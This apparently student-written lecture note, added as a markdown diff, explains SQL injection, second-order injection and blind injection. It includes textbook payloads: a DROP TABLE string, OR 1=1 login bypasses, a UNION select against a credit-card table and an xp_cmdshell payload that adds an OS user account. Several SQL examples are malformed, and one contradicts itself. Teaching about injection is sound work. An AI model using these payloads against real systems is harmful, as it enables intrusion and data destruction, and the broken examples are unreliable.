@@ -1,0 +1,141 @@
+# Lecture: <u>Web Technology and Web Application Security</u>
+## Sql injection
+__SQL injection__ usually occurs when you ask a user for input, like their username/userid, and instead of a name/id, the user gives you an SQL statement that you will unknowingly run on your database
+</br></br></br> 
+
+![Drag Racing](sql_injection.jpg)
+_Firgure 1.1_
+</br></br>
+__Explaination:__ From figure 1.1, the hacker can inject the ___malicious string___ from the client as __$user__ that can be drop all data from database, insert new data to database or get all user inforation from the database.
+
+### <u>Example 1</u>
+![Drag Racing](sql_example.jpg)
+</br>
+From the example, the ___malicious string___ is `'; DROP TABLE USERS;--`. Therefore the final sql is `SELECT passwd FROM USERS WHERE uname IS ''; DROP TABLE USERS;--`, it will get password from users table with condition uname is empty string and drop users table from the database.
+
+### <u>Example 2</u>
+__Authenication with Back-End DB__
+```PHP
+set UserFound = execute("SELECT * FROM UserTable  WHERE 
+username =' " & form("user") & " ' AND 
+password=' " & form("pwd") & " ' ");
+if not UserFound.EOF
+    Authenication correct
+else Fail
+```
++ From the code above hacker can attack at variable user and pwd, that mean hacker can inject ___malicious string___ to the back-end via these two variable but hacker cannot login to the website, if the result from the query is empty.
+
++ If hacker put `' OR 1=1 --` as a malicious string at user variable, it will returen ___true___ and then retrn all record as a result. It mean hacker can enter to the website, because the result is nut empty
+
+### <u>Example 3</u>
+Login using wildcard query  
+
+__Initial Query__
+```sql
+SELECT * FROM user = 'name' AND pwd = 'passwrd'
+```
+__Input__
+```
+' OR WHERE pwd LIKE '%'
+``` 
+For bith username and password  
+
+__Server execute__
+```sql
+SELECT * FROM user = '' OR WHERE pwd LIKE '%' AND pwd = '' OR WHERE pwd LIKE '%'
+```  
+
+__Summary :__ Hacker can login with the credential of the first person in the database, who is typically administrator, because wildcard can match any password that is in database
+
+### <u>Example 4</u>
+
+Add user account via sql injection  
+__Initial Query__
+```sql
+SELECT * FROM user = 'name' AND pwd = 'passwrd'
+```
+__Input__
+```
+'exec xp_cmdshell 'net user badguy badpwd'/ ADD --
+```
+__Server execute__
+```sql
+SELECT * FROM user = ''exec xp_cmdshell 'net user badguy badpwd'/ ADD -- AND pwd = 'passwrd'
+```
++ _badguy: it is the badguy username_  
++ _badpwd: it is the badguy password_  
+
+__Summary :__ Now, hacker can create their own password on the host database that mean hacker can modify the host database appropriatly.
+
+### <u>Example 5</u>
+Get data from another table  
+
+__Initial Query__
+```sql
+SELECT * FROM user = 'name' AND pwd = 'passwrd'
+```
+__Input__
+```
+' AND 1=0 UNION SELECT * FROM credicards --
+```
+__Server execute__
+```sql
+SELECT * FROM user = '' AND 1=0 UNION SELECT * FROM credicards --AND pwd = 'passwrd'
+```
+
+__Summary :__ First, hacker maker result from user table to be empty by using `AND 1=0`, it will always return empty record and then union the empty result with the result that get from creditcards table. It will return all record from the creditcards table. 
+
+---
+
+## Second-Order SQL Injection
+
+___Second-Order SQL Injection___ is a storing hacker's data in the database, that can be later used to conduct SQL injection.
+
+### <u>Example 1</u>
+
+__Code__
+```PHP
+new_passwd = request.getParameter("new_passwd")
+uname = session.getUsername();
+sql = "UPDATE USERS SET passwd= '"+ escape(new_passwd) + "' WHERE uname='" + uname + "'";
+```
+From code above Username not escape, because originally escape before entering DB, now it is inside our trust zone (DB)
+
+__Execute in database__
++ _new_passwd = "cracked"_
++ _uname = "admin"_  
+```SQL
+UPDATE USERS SET passwd = '12345' WHERE uname = 'admin';
+```
+
+__Summary :__ Now, hacker can store their own password that can use later to get data from database or do a SQL Injection.
+
+---
+## Blind SQL Injection
+
+ ___Blind SQL injection___ happen when an application is vulnerable to SQL injection, but its HTTP responses do not contain the results of the relevant SQL query or the details of any database errors.
+
+With ___blind SQL injection___ vulnerabilities, many techniques such as UNION attacks are not effective, because they rely on being able to see the results of the injected query within the application's responses. It is still possible to exploit blind SQL injection to access unauthorized data, but different techniques must be used. 
+
+#### Type of blind SQL Injection
++ ___Content-based___ : An attacker may verify whether a sent request returned true or false in a few ways.  
++ ___Time-based___ : This type of blind SQL injection relies on the database pausing for a specified amount of time, then returning the results, demonstrate successful SQL query executing. 
+
+__Example for content-based__
+```
+    /--Before manipulate--/
+    http://www.shop.local/item.php?id=34 
+
+    /--First manipulate--/
+    http://www.shop.local/item.php?id=34 and 1=2
+
+    /--Second first manipulate--/
+    http://www.shop.local/item.php?id=34 and 1=1
+```
+__Explaination__ : 
++ __Before manipulate__ : the link is a link that use to retrieve product that has id equals to 34 from the database
++ __First manipulate__ : Attacker manipulate the link that will cause query cannot return any record from database.
++ __Second manipulate__ : Attacker manipulate the link that will cause query can return product with id equal to 34 from database.
+
+If the second manipulate can return result from database, it means this page is vulnerable to SQL injection
+
